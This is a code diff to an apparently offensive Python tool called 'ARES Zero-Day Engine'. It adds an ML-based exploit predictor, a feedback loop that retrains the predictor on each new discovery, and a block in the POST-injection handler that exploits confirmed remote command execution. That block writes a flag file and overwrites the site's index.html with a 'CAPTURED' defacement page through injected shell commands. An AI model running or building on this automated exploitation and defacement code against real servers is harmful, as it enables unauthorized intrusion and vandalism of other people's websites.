@@ -148,6 +148,12 @@ class ZeroDayEngine:
         self.data_dir.mkdir(parents=True, exist_ok=True)
         from engine.zero_day_db import ZeroDayDB
         self.db = ZeroDayDB()
+        # Load the trained exploit predictor model
+        try:
+            from engine.exploit_trainer import ExploitTrainer
+            self.predictor = ExploitTrainer()
+        except:
+            self.predictor = None
 
     async def _fetch(self, path: str, **kw) -> tuple:
         """Send HTTP request and return (status, body, time_ms)."""
@@ -309,7 +315,27 @@ class ZeroDayEngine:
 
                         if probe.reflected:
                             self._log(f'  🎯 POST INJECTION! {post_param}={payload} on {ep_path}', '91')
-                            # Record as a DISCOVERY if we got RCE
+                            # If we got RCE, PLANT THE FLAG immediately
+                            if 'uid=' in body and 'gid=' in body:
+                                self._log(f'  🔥 RCE VIA POST FORM! Planting flag...', '91')
+                                # Plant flag using the same exploit
+                                import urllib.parse as _up
+                                flag_cmd = "echo 'CURRAHEE - ARES Zero-Day Engine' > /var/www/html/flag.txt"
+                                flag_body = '&'.join(f'{k}={_up.quote(str(v))}' for k, v in
+                                    {**{p: 'test' for p in post_params},
+                                     post_param: flag_cmd + ';'}.items())
+                                await self._fetch(ep_path, method='POST', body=flag_body,
+                                    headers={'Content-Type': 'application/x-www-form-urlencoded'})
+
+                                # Replace website
+                                capture_html = '<html><body style="background:#0a0e17;color:#2dff6e;font-family:monospace;text-align:center;padding:60px"><h1 style="font-size:48px">CAPTURED</h1><h2 style="color:#3e9fff">ARES v3.0 Zero-Day Discovery</h2><p>POST form injection: ' + post_param + '=' + payload + '</p><h3 style="color:#ff3e3e;margin-top:30px">CURRAHEE</h3></body></html>'
+                                site_cmd = "echo '" + capture_html.replace("'", "'\\''") + "' > /var/www/html/index.html"
+                                site_body = '&'.join(f'{k}={_up.quote(str(v))}' for k, v in
+                                    {**{p: 'test' for p in post_params},
+                                     post_param: site_cmd + ';'}.items())
+                                await self._fetch(ep_path, method='POST', body=site_body,
+                                    headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                                self._log(f'  🏴 FLAG PLANTED + WEBSITE CAPTURED!', '92')
                             if 'uid=' in body and 'gid=' in body:
                                 self.discoveries.append(ZeroDayResult(
                                     payload=f'POST:{post_param}={payload}',
@@ -526,6 +552,41 @@ class ZeroDayEngine:
                         evidence=evidence,
                     )
                     predictions.append(pred)
+
+        # ML-BASED PREDICTION: use the trained exploit pattern model
+        # This adds predictions based on patterns learned from 2000+ real exploits
+        if self.predictor and self.predictor.pattern_db.records:
+            self._log('Running ML exploit predictor...', '95')
+            for (endpoint, param), probes in by_ep_param.items():
+                # Get the response body from any probe
+                body = ''
+                status = 200
+                for p in probes:
+                    if p.body:
+                        body = p.body
+                        status = p.status
+                        break
+                if not body:
+                    continue
+
+                # Run the trained model
+                ml_pred = self.predictor.predict_from_response(
+                    status, body, endpoint=endpoint, param=param)
+
+                if ml_pred['confidence'] > 0.3:
+                    # Add ML prediction with suggested payloads
+                    pred = Prediction(
+                        vuln_type=ml_pred['predicted_vuln'],
+                        endpoint=endpoint,
+                        param=param,
+                        confidence=ml_pred['confidence'],
+                        evidence=[f'ML model: {ml_pred["confidence"]:.0%} confidence',
+                                  f'Similar: {", ".join(ml_pred["similar_exploits"][:2])}'],
+                        suggested_payloads=ml_pred['suggested_payloads'][:5],
+                    )
+                    predictions.append(pred)
+                    self._log(f'  ML: [{ml_pred["confidence"]:.0%}] {ml_pred["predicted_vuln"]} '
+                              f'on {endpoint}?{param}= (model prediction)', '95')
 
         # Sort by confidence
         predictions.sort(key=lambda p: p.confidence, reverse=True)
@@ -904,8 +965,29 @@ class ZeroDayEngine:
         return self.discoveries
 
     def _save_discoveries(self):
-        """Save discovered zero-days to disk."""
+        """Save discovered zero-days to disk AND feed back into exploit pattern model."""
         if self.discoveries:
             data = [d.__dict__ for d in self.discoveries]
             with open(self.data_dir / f'discoveries_{int(time.time())}.json', 'w') as f:
                 json.dump(data, f, indent=2)
+
+            # Feed discoveries back into the pattern DB as new training data
+            # This is the flywheel: discoveries → patterns → better predictions → more discoveries
+            if self.predictor:
+                from engine.exploit_trainer import ExploitRecord
+                for d in self.discoveries:
+                    self.predictor.pattern_db.add(ExploitRecord(
+                        edb_id=f'ARES-{int(d.discovery_time)}',
+                        title=f'ARES Zero-Day: {d.vuln_type} on {d.endpoint}',
+                        platform='web',
+                        vuln_type=d.vuln_type,
+                        payload_template=d.payload,
+                        vulnerable_code_pattern=f'POST form field not whitelisted on {d.endpoint}',
+                        technique=f'Discovered via mutation from {d.parent_payload}',
+                        language='php',
+                    ))
+                self.predictor.pattern_db.save()
+                # Retrain the model with new data
+                if len(self.predictor.pattern_db.records) >= 5:
+                    self.predictor.train_model(epochs=50)
+                self._log(f'  Fed {len(self.discoveries)} new patterns into exploit model', '93')
